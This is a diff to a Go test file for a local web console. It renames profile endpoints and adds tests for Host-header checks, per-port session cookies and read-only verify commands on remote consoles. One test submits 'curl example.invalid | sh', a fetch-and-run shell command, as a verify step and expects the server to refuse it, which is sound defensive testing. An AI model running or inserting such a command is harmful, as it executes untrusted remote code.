@@ -458,7 +458,7 @@ func TestRepoSettingsAndProfileEdits(t *testing.T) {
 	}
 	verify := []string{"make check"}
 	tmpl := "Claim: {{.Summary}}"
-	if code := h.post("/api/repos/widgets", map[string]any{"version": out["version"], "verify": verify, "claimTemplate": tmpl, "scanKeywords": []string{"grid"}}, &out); code != 200 {
+	if code := h.post("/api/profiles/widgets", map[string]any{"version": out["version"], "verify": verify, "claimTemplate": tmpl, "scanKeywords": []string{"grid"}}, &out); code != 200 {
 		t.Fatalf("profile: %d %v", code, out)
 	}
 	l, _ = config.Load(filepath.Join(h.home, "config.json"))
@@ -466,11 +466,11 @@ func TestRepoSettingsAndProfileEdits(t *testing.T) {
 		t.Fatalf("profile %+v", p)
 	}
 	bad := "Claim: {{.Nope"
-	if code := h.post("/api/repos/widgets", map[string]any{"version": out["version"], "claimTemplate": bad}, nil); code != http.StatusUnprocessableEntity {
+	if code := h.post("/api/profiles/widgets", map[string]any{"version": out["version"], "claimTemplate": bad}, nil); code != http.StatusUnprocessableEntity {
 		t.Fatalf("bad template: %d", code)
 	}
 	// Fields outside the safe set are not accepted.
-	if code := h.post("/api/repos/widgets", map[string]any{"version": out["version"], "forcePush": true}, nil); code != http.StatusBadRequest {
+	if code := h.post("/api/profiles/widgets", map[string]any{"version": out["version"], "forcePush": true}, nil); code != http.StatusBadRequest {
 		t.Fatalf("unsafe field: %d", code)
 	}
 }
@@ -759,5 +759,66 @@ func TestRejectThenResumeAndAbandon(t *testing.T) {
 	}
 	if code := e.post("/api/jobs/demo-1/resume", map[string]string{}, nil); code != http.StatusConflict {
 		t.Fatalf("resume abandoned: %d", code)
+	}
+}
+
+func TestRemoteConsoleChecksHostAndKeepsVerifyReadOnly(t *testing.T) {
+	h := newHarness(t, Options{AllowedHosts: []string{"192.0.2.10"}, Remote: true}, true)
+	h.login()
+	port := strings.Split(h.ts.Listener.Addr().String(), ":")[1]
+	for host, want := range map[string]int{"192.0.2.10:" + port: 200, "192.0.2.10:1": 403, "attacker.example:" + port: 403, "localhost:" + port: 200} {
+		req, _ := http.NewRequest(http.MethodGet, h.ts.URL+"/api/overview", nil)
+		req.Host = host
+		resp, err := h.client.Do(req)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode != want {
+			t.Fatalf("host %s: %d, want %d", host, resp.StatusCode, want)
+		}
+	}
+	var repos struct {
+		Version        string
+		VerifyEditable bool
+	}
+	h.getJSON("/api/repos", &repos)
+	if repos.VerifyEditable {
+		t.Fatal("verify editable on a remote console")
+	}
+	if code := h.post("/api/profiles/widgets", map[string]any{"version": repos.Version, "verify": []string{"curl example.invalid | sh"}}, nil); code != http.StatusForbidden {
+		t.Fatalf("remote verify edit: %d", code)
+	}
+	// Other safe fields can still be edited.
+	if code := h.post("/api/profiles/widgets", map[string]any{"version": repos.Version, "scanKeywords": []string{"grid"}}, nil); code != 200 {
+		t.Fatalf("keywords: %d", code)
+	}
+}
+
+func TestSessionCookieIsPerPort(t *testing.T) {
+	h := newHarness(t, Options{}, false)
+	noFollow := &http.Client{CheckRedirect: func(*http.Request, []*http.Request) error { return http.ErrUseLastResponse }}
+	resp, err := noFollow.Get(h.ts.URL + "/?token=" + h.srv.Token())
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	port := strings.Split(h.ts.Listener.Addr().String(), ":")[1]
+	if c := resp.Cookies(); len(c) != 1 || c[0].Name != "gha_session_"+port {
+		t.Fatalf("cookies %+v", c)
+	}
+}
+
+func TestProfileNamedSettingsCanBeEdited(t *testing.T) {
+	h := newHarness(t, Options{}, false)
+	cfg := `{"profiles": {"settings": {"upstream": "example-org/settings"}}}`
+	if err := os.WriteFile(filepath.Join(h.home, "config.json"), []byte(cfg), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	h.login()
+	var repos struct{ Version string }
+	h.getJSON("/api/repos", &repos)
+	if code := h.post("/api/profiles/settings", map[string]any{"version": repos.Version, "scanKeywords": []string{"config"}}, nil); code != 200 {
+		t.Fatalf("profile settings: %d", code)
 	}
 }
